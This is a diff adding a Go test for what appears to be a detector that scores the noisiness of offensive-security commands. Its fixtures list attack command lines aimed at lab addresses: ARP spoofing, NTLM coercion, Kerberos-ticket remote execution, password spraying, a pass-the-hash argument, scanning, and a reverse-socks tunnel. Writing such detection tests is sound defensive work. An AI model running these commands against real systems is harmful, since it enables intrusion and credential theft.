@@ -585,3 +585,81 @@ func TestCompileBundle_RealResearchCorpus(t *testing.T) {
 		t.Errorf("AnalyzeCommand avg latency too high: %s", avgEval)
 	}
 }
+
+func TestTaxonomy_CommandPositionPrefixesAndModifiers(t *testing.T) {
+	idx := DefaultIndex()
+
+	// 1. Kali + non-Kali host-interacting tools in command position (including through wrappers & prefixes)
+	hits := []struct {
+		cmd      string
+		minNoise int
+	}{
+		{"sudo bettercap -iface eth0 -eval 'arp.spoof on'", 80},
+		{"proxychains4 -q coercer coerce -t 10.10.20.10 -l 10.10.20.5", 85},
+		{"KRB5CCNAME=admin.ccache impacket-dcomexec -k acme.local/admin@10.10.20.14", 85},
+		{"impacket-futurebrandnewscript acme.local/user@10.10.20.10", 65},
+		{"python3 /opt/tools/PetitPotam.py 10.10.20.5 10.10.20.10", 85},
+		{"timeout 60 hydra -L users.txt -P pass.txt ssh://10.10.20.14", 80},
+		{"httpx-toolkit -u https://app.acme.local -title -tech-detect", 50},
+		{"dirsearch -u https://app.acme.local -w words.txt", 70},
+		{"dalfox url https://app.acme.local/search?q=1", 75},
+		{"trevorspray -e -u users.txt -p Winter2026!", 80},
+		{"atk6-fake_router6 eth0 fe80::1", 80},
+		{"sliver-server daemon", 85},
+		{"zmap -p 443 10.10.20.0/24", 80},
+	}
+	for _, tc := range hits {
+		m := idx.AnalyzeCommand(tc.cmd)
+		if len(m) == 0 {
+			t.Errorf("expected taxonomy match for %q, got 0", tc.cmd)
+			continue
+		}
+		if m[0].NoiseScore < tc.minNoise {
+			t.Errorf("command %q: top noise = %d (%s), want >= %d", tc.cmd, m[0].NoiseScore, m[0].ID, tc.minNoise)
+		}
+	}
+
+	// 2. Common-word Kali tool names in ARGUMENT position must NOT false-positive on benign DevOps commands
+	benign := []string{
+		"grep -rn above src/",
+		"git commit -m 'fix fierce bed spray in parser'",
+		"kubectl get pods -l tier=empire",
+		"echo 'spike siege ruler bore villain havoc'",
+		"ls -la ./bed ./above ./spray",
+	}
+	for _, cmd := range benign {
+		if m := idx.AnalyzeCommand(cmd); len(m) > 0 {
+			t.Errorf("expected 0 matches for benign DevOps command %q, got %+v", cmd, m)
+		}
+	}
+
+	// 3. Behavioral flag modifiers (passive dampener + high-concurrency escalator)
+	if m := idx.AnalyzeCommand("responder -I eth0 -A"); len(m) == 0 || m[0].NoiseScore > 30 {
+		t.Errorf("expected responder -A passive mode <= 30, got %+v", m)
+	}
+	if m := idx.AnalyzeCommand("bloodhound-python -d acme.local -c DCOnly"); len(m) == 0 || m[0].NoiseScore > 60 {
+		t.Errorf("expected bloodhound-python -c DCOnly <= 60, got %+v", m)
+	}
+	if m := idx.AnalyzeCommand("ffuf -u https://app.acme.local/FUZZ -w words.txt -t 100"); len(m) == 0 || m[0].NoiseScore < 80 {
+		t.Errorf("expected ffuf -t 100 high-concurrency bump >= 80, got %+v", m)
+	}
+
+	// 4. Avenue 2A: Tool-agnostic behavioral intent scoring on renamed/unclassified binaries
+	intentCases := []struct {
+		cmd      string
+		minNoise int
+		wantID   string
+	}{
+		{"./custom_fuzzer -u https://app.acme.local/FUZZ -w /usr/share/seclists/raft-medium.txt -t 40", 70, "aits-intent-web-fuzz"},
+		{"./my_sweeper 10.10.20.0/24 --rate 1000", 75, "aits-intent-port-sweep"},
+		{"./ad_util -dc-ip 10.10.20.10 -hashes aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117ad06bdd830b7586c", 85, "aits-intent-ad-cred"},
+		{"./auth_checker -L users.txt -P passwords.txt smb://10.10.20.14", 80, "aits-intent-online-spray"},
+		{"./stealth_agent -connect 10.10.20.5:8000 R:socks", 75, "aits-intent-revshell-tunnel"},
+	}
+	for _, tc := range intentCases {
+		m := idx.AnalyzeCommand(tc.cmd)
+		if len(m) == 0 || m[0].NoiseScore < tc.minNoise || m[0].ID != tc.wantID {
+			t.Errorf("intent case %q: got %+v, want id=%s score>=%d", tc.cmd, m, tc.wantID, tc.minNoise)
+		}
+	}
+}
